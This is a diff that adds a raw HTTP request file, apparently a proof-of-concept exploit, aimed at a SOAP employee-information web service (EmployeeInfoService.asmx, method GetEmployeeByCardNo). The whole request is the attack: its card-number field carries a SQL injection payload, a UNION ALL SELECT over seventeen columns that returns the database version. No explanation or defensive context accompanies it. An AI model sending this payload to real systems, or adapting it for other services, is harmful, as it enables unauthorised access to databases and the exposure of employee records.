@@ -1,0 +1,17 @@
+POST /Service/EmployeeInfoService.asmx HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 474
+Content-Type: text/xml; charset=utf-8
+Soapaction: "http://tempuri.org/GetEmployeeByCardNo"
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 14_3_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.15
+
+<?xml version="1.0" encoding="utf-8"?>
+<soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+ <soap:Body>
+  <GetEmployeeByCardNo xmlns="http://tempuri.org/">
+   <strCardNo>1' UNION ALL SELECT NULL,@@version,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--</strCardNo>
+  </GetEmployeeByCardNo>
+ </soap:Body>
+</soap:Envelope>
